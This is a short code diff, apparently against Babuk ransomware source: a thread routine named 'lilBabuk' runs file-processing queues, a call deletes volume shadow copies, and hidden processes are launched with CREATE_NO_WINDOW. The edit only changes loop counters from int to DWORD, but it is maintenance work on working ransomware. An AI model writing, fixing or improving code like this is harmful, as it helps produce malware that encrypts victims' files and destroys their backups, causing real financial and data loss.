@@ -917,7 +917,7 @@ void entry() {
             _memset((BYTE*)hP_Threads, 0, dwNumberOfThreadsDivideBy2 * sizeof(HANDLE));
             _memset((BYTE*)hF_Threads, 0, dwNumberOfThreadsDivideBy2 * sizeof(HANDLE));
 
-            for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
+            for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 hP_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)1, 0, 0);
                 hF_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)(UINT_PTR)(i + 2), 0, 0);
             }
@@ -1002,15 +1002,15 @@ void entry() {
       if (CreateProcessW(0, cl, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } }
 
         end:;
-            for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
+            for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 _que_push(&que_p, 0, TRUE);
             }
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hP_Threads, TRUE, INFINITE);
 
-            for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
+            for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 _que_push(&que_h, 0, TRUE);
             }
-            for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
+            for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 _que_push(&que_f[i % g_npools], 0, TRUE);
             }
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hF_Threads, TRUE, INFINITE);
@@ -1030,7 +1030,7 @@ void entry() {
             }
 
             _remove_shadows();
-            for (int i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
+            for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 CloseHandle(hP_Threads[i]);
                 CloseHandle(hF_Threads[i]);
             }
